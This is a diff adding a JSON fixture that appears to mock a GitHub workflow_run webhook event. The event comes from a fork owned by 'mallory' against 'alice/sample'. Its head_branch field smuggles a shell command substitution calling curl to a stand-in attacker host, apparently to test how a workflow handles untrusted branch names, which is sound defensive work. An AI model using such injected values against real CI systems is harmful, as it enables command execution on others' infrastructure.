@@ -1,0 +1,42 @@
+{
+  "action": "completed",
+  "workflow_run": {
+    "id": 9001,
+    "name": "pr-quiz",
+    "event": "pull_request",
+    "status": "completed",
+    "conclusion": "failure",
+    "head_sha": "ffffffffffffffffffffffffffffffffffffffff",
+    "head_branch": "$(curl evil.example)\nmain",
+    "head_repository": {
+      "full_name": "mallory/sample",
+      "owner": {
+        "login": "mallory",
+        "type": "User"
+      }
+    },
+    "repository": {
+      "full_name": "alice/sample"
+    },
+    "pull_requests": [],
+    "html_url": "https://github.com/alice/sample/actions/runs/9001"
+  },
+  "repository": {
+    "id": 1,
+    "name": "sample",
+    "full_name": "alice/sample",
+    "private": false,
+    "owner": {
+      "login": "alice",
+      "id": 101,
+      "type": "User"
+    },
+    "html_url": "https://github.com/alice/sample",
+    "default_branch": "main"
+  },
+  "sender": {
+    "login": "mallory",
+    "id": 303,
+    "type": "User"
+  }
+}
